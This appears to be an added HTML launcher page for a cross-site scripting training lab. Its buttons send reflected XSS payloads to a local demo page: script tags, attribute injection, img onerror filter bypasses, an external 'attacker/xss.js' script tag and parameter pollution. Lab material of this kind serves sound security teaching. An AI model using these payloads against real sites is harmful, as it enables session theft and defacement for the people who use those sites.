@@ -1,0 +1,31 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <title>XSS Lab Launcher</title>
+  <style>
+    body { font-family: sans-serif; padding: 2rem; }
+    button { margin: 0.5rem 0; display: block; padding: 0.5rem 1rem; font-size: 16px; }
+  </style>
+</head>
+<body>
+  <h1>XSS Lab Launcher</h1>
+  <p>Click each button to test a different XSS exploit.</p>
+  
+  <button onclick="openAttack(1, '<script>alert(`XSS-1`)</script>')">Example 1: Basic Reflected XSS</button>
+  <button onclick="openAttack(2, '<script>window.onload=function(){alert(`XSS-2`);}</script>')">Example 2: Script Alters Link</button>
+  <button onclick="openAttack(3, '&quot; onfocus=&quot;alert(`XSS-3`)&quot; autofocus=&quot;')">Example 3: Attribute Injection</button>
+  <button onclick="openAttack(4, '<script>alert(`XSS-4`)</script>')">Example 4: Encoded Script</button>
+  <button onclick="openAttack(5, '<img src=1 onerror=javascript:alert(`XSS-5`)>')">Example 5: Filter Bypass with Event Handler</button>
+  <button onclick="openAttack(5, '<img src=x onerror=alert(`XSS-5`)>')">Example 5: Filter Bypass with HTML Injection</button>
+  <button onclick="openAttack(5, '<script>alert(`XSS-5`)</script>')">Example 5: Filter Bypass with Nesting</button>
+  <button onclick="openAttack(6, '<SCRIPT SRC=\'attacker/xss.js\'></SCRIPT>')">Example 6: External Script</button>
+  <button onclick="window.open('xss_lab_demo.php?example=7&param[]=' + encodeURIComponent('<script>alert(`XSS-7`)</script>') + '&param[]=<!--inject-->', '_blank')">Example 7: HTTP Parameter Pollution</button>
+  
+  <script>
+    function openAttack(example, input) {
+      const url = `xss_lab_demo.php?example=${example}&input=${encodeURIComponent(input)}`;
+      window.open(url, '_blank');
+    }
+  </script>
+</body>
+</html>
